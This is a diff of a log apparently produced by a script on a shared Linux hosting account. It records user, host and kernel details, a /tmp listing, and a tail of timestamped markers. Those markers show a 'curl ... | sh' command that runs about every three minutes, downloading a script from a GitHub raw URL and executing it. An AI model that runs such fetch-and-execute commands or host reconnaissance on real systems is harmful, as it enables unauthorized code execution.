@@ -1,4 +1,4 @@
-=== HUNT8154 BEGIN 1798339355 Sun Dec 27 02:42:35 UTC 2026 ===
+=== HUNT8154 BEGIN 1798339897 Sun Dec 27 02:51:37 UTC 2026 ===
 uid=1147(oneminu1) gid=1152(oneminu1) groups=1152(oneminu1)
 s12751.usc1.stableserver.net
 Linux s12751.usc1.stableserver.net 5.14.0-570.32.1.el9_6.x86_64 #1 SMP PREEMPT_DYNAMIC Wed Aug 6 11:30:41 EDT 2025 x86_64 x86_64 x86_64 GNU/Linux
@@ -247,7 +247,7 @@ awk '$4 ~ /:22:20:/ && $7 !~ /\.(css|js|png|jpg|woff2)/ {
 
 === TMP
 total 7880
-drwx------ 59 oneminu1 oneminu1    4096 Dec 26 23:55 .
+drwx------ 59 oneminu1 oneminu1    4096 Dec 27 02:50 .
 drwxr-xr-x 19 root     root        4096 Jul 15 11:30 ..
 drwx------  3 oneminu1 oneminu1    4096 Dec 12 22:21 .cache
 drwx------  4 oneminu1 oneminu1    4096 Dec 12 22:21 .config
@@ -369,19 +369,19 @@ drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 pulse-PKdhtXMmr18n
 -rw-r--r--  1 oneminu1 oneminu1    1199 Dec 12 20:19 z.sh
 === MARKER_TAIL
 ithubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-27T02:30:26+00:00 uid=1147 cmd=true
-marker 2026-12-27T02:30:33+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-27T02:30:35+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-27T02:33:25+00:00 uid=1147 cmd=true
-marker 2026-12-27T02:33:33+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-27T02:33:35+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-27T02:36:27+00:00 uid=1147 cmd=true
-marker 2026-12-27T02:36:34+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-27T02:36:37+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
 marker 2026-12-27T02:39:28+00:00 uid=1147 cmd=true
 marker 2026-12-27T02:39:35+00:00 uid=1147 cmd=sleep 7
 marker 2026-12-27T02:39:37+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
 marker 2026-12-27T02:42:28+00:00 uid=1147 cmd=true
 marker 2026-12-27T02:42:35+00:00 uid=1147 cmd=sleep 7
-=== END Sun Dec 27 02:42:37 UTC 2026 ===
+marker 2026-12-27T02:42:37+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-27T02:45:29+00:00 uid=1147 cmd=true
+marker 2026-12-27T02:45:36+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-27T02:45:39+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-27T02:48:30+00:00 uid=1147 cmd=true
+marker 2026-12-27T02:48:37+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-27T02:48:39+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-27T02:51:30+00:00 uid=1147 cmd=true
+marker 2026-12-27T02:51:37+00:00 uid=1147 cmd=sleep 7
+=== END Sun Dec 27 02:51:39 UTC 2026 ===
 HUNT8154DONE
